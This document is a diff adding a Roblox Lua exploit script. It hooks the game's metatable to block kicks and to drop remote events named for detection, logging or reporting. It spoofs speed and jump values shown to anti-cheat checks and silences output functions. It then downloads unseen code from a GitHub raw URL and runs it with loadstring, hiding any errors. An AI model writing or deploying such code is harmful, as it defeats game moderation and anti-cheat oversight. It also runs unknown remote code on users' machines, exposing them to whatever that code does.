@@ -1,0 +1,63 @@
+-- [[ 1. Advanced Bypass Layer ]]
+local mt = getrawmetatable(game)
+local oldNamecall = mt.__namecall
+local oldIndex = mt.__index
+setreadonly(mt, false)
+
+mt.__namecall = newcclosure(function(self, ...)
+    local method = getnamecallmethod()
+    local args = {...}
+
+    if not checkcaller() then
+        if method == "Kick" or method == "kick" or method == "Destroy" then
+            if self == game.Players.LocalPlayer then return nil end
+        end
+
+        if method == "FireServer" then
+            -- Anti-Rate Limit & Random Delay
+            task.wait(math.random(1, 50) / 1000) -- Adds 0.001~0.05s random delay
+            
+            local eventName = tostring(self):lower()
+            if eventName:find("detection") or eventName:find("log") or eventName:find("report") then
+                return nil 
+            end
+        end
+        
+        if method == "SetCore" or method == "GetCore" then
+            return nil
+        end
+    end
+
+    return oldNamecall(self, unpack(args))
+end)
+
+mt.__index = newcclosure(function(self, key)
+    if not checkcaller() then
+        if key == "WalkSpeed" then return 16 end
+        if key == "JumpPower" then return 50 end
+        if key == "getgenv" or key == "getreg" or key == "getrenv" then return nil end
+    end
+    return oldIndex(self, key)
+end)
+
+setreadonly(mt, true)
+
+-- [[ 2. Silence Logs ]]
+if hookfunction then
+    local noop = function() return end
+    hookfunction(print, noop)
+    hookfunction(warn, noop)
+    hookfunction(error, noop)
+    if game.Players.LocalPlayer then
+        hookfunction(game.Players.LocalPlayer.Kick, noop)
+    end
+end
+
+setfflag("DebugDisableStallOnHalt", "True")
+
+-- [[ 3. Execute Script with Safety ]]
+task.spawn(function()
+    pcall(function()
+        loadstring(game:HttpGet("https://raw.githubusercontent.com/qaz12345579/aa/c488aa27c30e68784586b206df5bbc6719b68367/haha"))()
+    end)
+end)
